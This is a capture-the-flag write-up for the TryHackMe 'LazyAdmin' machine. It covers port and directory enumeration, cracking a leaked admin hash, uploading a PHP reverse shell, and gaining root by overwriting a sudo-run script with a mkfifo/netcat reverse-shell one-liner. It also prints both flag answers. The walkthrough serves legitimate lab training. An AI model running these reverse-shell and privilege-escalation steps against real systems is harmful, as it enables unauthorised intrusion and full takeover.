@@ -1,0 +1,114 @@
+🐧 TryHackMe - LazyAdmin Writeup
+📌 General Information
+
+    Platform: TryHackMe
+
+    Machine: LazyAdmin
+
+    Difficulty: Easy
+
+Objective: Capture the user.txt and root.txt flags
+
+🔎 Enumeration
+The first step in any CTF is port and service enumeration with Nmap. I used the flags -sC (default scripts), -sV (version detection), and -Pn (skip host discovery).
+
+    nmap -Pn -sC -sV -oN ./lazyadmin.nmap 10.10.110.22
+
+The scan revealed:
+
+    22/tcp → SSH (OpenSSH 7.2p2 Ubuntu)
+
+    80/tcp → HTTP (Apache 2.4.18)
+
+This indicates a running web server and possible use of SSH credentials later on.
+
+📂 Directory Enumeration
+Using Gobuster, I discovered hidden directories on the web server:
+
+    gobuster dir -u http://10.10.110.22/ -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt
+
+The scan revealed the /content/ folder.
+
+⚙️ Exploitation
+Inside /content/inc/mysql_backup/, I found an exposed SQL backup file:
+
+    wget http://10.10.110.22/content/inc/mysql_backup/mysql_bakup_20191129023059-1.5.1.sql
+
+Inspecting the file revealed a password hash:
+
+    "passwd\";s:32:\"42f749ade7f9e195bf475f37a44cafcb\
+
+I looked it up on CrackStation and got:
+
+    Password: Password123
+
+Discovered credentials:
+
+    Username: manager
+
+    Password: Password123
+
+I successfully logged into the admin panel at http://10.10.110.22/content/as/.
+
+🐚 Gaining Access (Reverse Shell)
+To get an interactive shell, I uploaded the Pentestmonkey PHP Reverse Shell:
+
+    wget https://raw.githubusercontent.com/pentestmonkey/php-reverse-shell/master/php-reverse-shell.php
+
+I configured the IP/port, started a Netcat listener:
+
+    nc -lvnp 4444
+
+Accessing the PHP file in the browser gave me a shell.
+To make it interactive:
+
+    python -c 'import pty; pty.spawn("/bin/bash")'
+
+
+🔑 Privilege Escalation
+First, I grabbed the user flag:
+
+    cd /home/itguy
+    cat user.txt
+    THM{63e5bce9271952aad1113b6f1ac28a07}
+
+
+Then I checked for sudo permissions and found an interesting script:
+
+    sudo -l
+    cat /home/itguy/backup.pl
+    cat /etc/copy.sh
+
+The script called /etc/copy.sh, which was writable. This allowed me to inject commands.
+I replaced its contents with a reverse shell:
+
+    echo "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f | /bin/sh -i 2>&1 | nc <ip> 5554 > /tmp/f" > /etc/copy.sh
+
+Started a listener:
+
+    nc -lvnp 5554
+
+Then executed the Perl script with root privileges:
+
+    sudo /usr/bin/perl /home/itguy/backup.pl
+
+🏆 Root Flag
+In the new root shell:
+
+    cd /root
+    cat root.txt
+    THM{6637f41d0177b6f37cb20d775124699f}
+
+
+✅ Conclusion
+The LazyAdmin CTF highlighted several common security issues:
+
+    Exposed backup files with sensitive credentials
+
+    Weak and easily crackable passwords
+
+    Credential reuse across admin panels
+
+    Privilege escalation via insecure scripts
+
+It was an excellent exercise in enumeration, web exploitation, lateral movement, and privilege escalation.
